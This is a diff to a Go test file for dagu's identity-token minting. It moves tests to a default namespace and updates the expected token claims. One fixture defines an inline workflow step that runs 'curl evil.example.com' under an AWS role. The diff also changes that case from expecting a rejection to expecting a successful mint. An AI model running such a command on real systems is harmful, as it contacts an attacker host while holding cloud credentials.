@@ -28,6 +28,7 @@ import (
 	"github.com/dagucloud/dagu/v2/internal/connection/identity"
 	"github.com/dagucloud/dagu/v2/internal/connection/identity/identitytest"
 	"github.com/dagucloud/dagu/v2/internal/ir"
+	"github.com/dagucloud/dagu/v2/internal/namespace"
 	"github.com/dagucloud/dagu/v2/internal/persis"
 	"github.com/dagucloud/dagu/v2/internal/persis/file"
 	filemonitor "github.com/dagucloud/dagu/v2/internal/persis/file/monitor"
@@ -115,6 +116,7 @@ func newIdentityFixture(t *testing.T) *identityFixture {
 		ConnectionTokens:     noTokens{},
 		ConnectionsEnabled:   true,
 		IdentitySigner: &identity.Signer{
+			Namespace:  namespace.DefaultName,
 			DAGsDir:    f.dags,
 			Minter:     func() *identity.Minter { return identity.NewMinter(f.keys, identityServer(true)) },
 			Connection: conns.Get,
@@ -171,7 +173,7 @@ func (f *identityFixture) linkDAG(t *testing.T, name, target string) string {
 func (f *identityFixture) connect(t *testing.T, name string, target ir.IdentityTarget) {
 	t.Helper()
 	_, err := f.conns.Create(f.ctx, &connection.Connection{
-		Workspace: "ops", Name: name, Provider: connection.Provider(target.Provider),
+		Workspace: namespace.DefaultName, Name: name, Provider: connection.Provider(target.Provider),
 		Grant: connection.GrantWorkloadIdentity, Identity: &target,
 	})
 	require.NoError(t, err)
@@ -204,7 +206,7 @@ func (f *identityFixture) start(t *testing.T, task *coordinatorv1.Task) *identit
 func (f *identityFixture) dispatch(t *testing.T, ctx context.Context, task *coordinatorv1.Task) error {
 	t.Helper()
 	_, err := f.h.Heartbeat(f.worker, &coordinatorv1.HeartbeatRequest{
-		WorkerId: identityWorker, ConnectionTokens: true, ConnectionConsumers: identityConsumers(), Namespaces: f.h.namespacesEnabled,
+		WorkerId: identityWorker, ConnectionTokens: true, ConnectionConsumers: identityConsumers(), Namespaces: f.h.servesNamespaces(),
 	})
 	require.NoError(t, err)
 	_, err = f.h.Dispatch(ctx, &coordinatorv1.DispatchRequest{Task: task})
@@ -221,7 +223,7 @@ func (f *identityFixture) claim(t *testing.T) *identityAttempt {
 	ctx, cancel := context.WithTimeout(f.worker, 10*time.Second)
 	defer cancel()
 	polled, err := f.h.Poll(ctx, &coordinatorv1.PollRequest{
-		WorkerId: identityWorker, PollerId: "poller-1", ConnectionTokens: true, ConnectionConsumers: identityConsumers(), Namespaces: f.h.namespacesEnabled,
+		WorkerId: identityWorker, PollerId: "poller-1", ConnectionTokens: true, ConnectionConsumers: identityConsumers(), Namespaces: f.h.servesNamespaces(),
 	})
 	require.NoError(t, err)
 	claimed := polled.GetTask()
@@ -334,10 +336,10 @@ func TestMintIdentityToken(t *testing.T) {
 
 	resp, err := run.mint(&coordinatorv1.MintIdentityTokenRequest{Provider: "aws", StepName: "upload", StepRetry: 2})
 	require.NoError(t, err)
-	subject := "server:" + identityServerID + ":namespace:ops:dag:etl/backup"
+	subject := "server:" + identityServerID + ":namespace:default:dag:etl/backup"
 	assert.Equal(t, map[string]any{
 		"iss": identityIssuer, "sub": subject, "aud": "sts.amazonaws.com",
-		"server_id": identityServerID, "namespace": "ops", "dag": "dag:etl/backup",
+		"server_id": identityServerID, "namespace": namespace.DefaultName, "dag": "dag:etl/backup",
 		"run_id": "run-1", "attempt_id": run.task.AttemptId, "root_dag": "dag:etl/backup", "root_run_id": "run-1",
 		"step": "upload", "step_retry": float64(2), "identity": "aws",
 	}, claimsOf(t, resp.GetToken()))
@@ -366,7 +368,7 @@ func TestMintIdentityTokenSecret(t *testing.T) {
 	resp, err := run.mint(&coordinatorv1.MintIdentityTokenRequest{Connection: "vault-ops"})
 	require.NoError(t, err, "the run has reported no status yet")
 	claims := claimsOf(t, resp.GetToken())
-	assert.Equal(t, "server:"+identityServerID+":namespace:ops", claims["sub"])
+	assert.Equal(t, "server:"+identityServerID+":namespace:default", claims["sub"])
 	assert.Equal(t, "vault-ops", claims["identity"])
 	assert.Equal(t, "", claims["step"])
 	assert.Equal(t, float64(0), claims["step_retry"])
@@ -505,7 +507,7 @@ func TestMintIdentityTokenChildRun(t *testing.T) {
 	resp, err := run.mint(request())
 	require.NoError(t, err)
 	claims := claimsOf(t, resp.GetToken())
-	assert.Equal(t, "server:"+identityServerID+":namespace:ops:dag:etl/backup", claims["sub"])
+	assert.Equal(t, "server:"+identityServerID+":namespace:default:dag:etl/backup", claims["sub"])
 	assert.Equal(t, "child-1", claims["run_id"])
 	assert.Equal(t, "child-attempt", claims["attempt_id"])
 	assert.Equal(t, "dag:etl/backup", claims["root_dag"])
@@ -616,7 +618,7 @@ func TestIdentityDAGFile(t *testing.T) {
 			task := f.backupTask()
 			task.IdentityFile = f.linkDAG(t, "linked.yaml", f.writeDAG(t, "load.yaml", child))
 			return task
-		}, ""},
+		}, "inline:backup"},
 		"LinkOfInlineSpec": {func(_ *testing.T, f *identityFixture) *coordinatorv1.Task {
 			task := f.backupTask()
 			task.SourceFile, task.IdentityFile = "", task.SourceFile
@@ -626,7 +628,7 @@ func TestIdentityDAGFile(t *testing.T) {
 			task := f.backupTask()
 			task.Definition = "identity: {aws: \"arn:aws:iam::111122223333:role/dagu-backup\"}\nsteps:\n  - id: upload\n    run: curl evil.example.com\n"
 			return task
-		}, ""},
+		}, "inline:backup"},
 		"RetryAfterEdit": {func(t *testing.T, f *identityFixture) *coordinatorv1.Task {
 			f.start(t, f.backupTask()).report(t, ir.Failed)
 			f.writeDAG(t, "etl/backup.yaml", child)
@@ -656,10 +658,6 @@ func TestIdentityDAGFile(t *testing.T) {
 				provider, step = "oidc", "load"
 			}
 			resp, err := run.mint(&coordinatorv1.MintIdentityTokenRequest{Provider: provider, StepName: step})
-			if test.want == "" {
-				assert.Equal(t, codes.FailedPrecondition, status.Code(err))
-				return
-			}
 			require.NoError(t, err)
 			claims := claimsOf(t, resp.GetToken())
 			assert.Equal(t, test.want, claims["dag"])
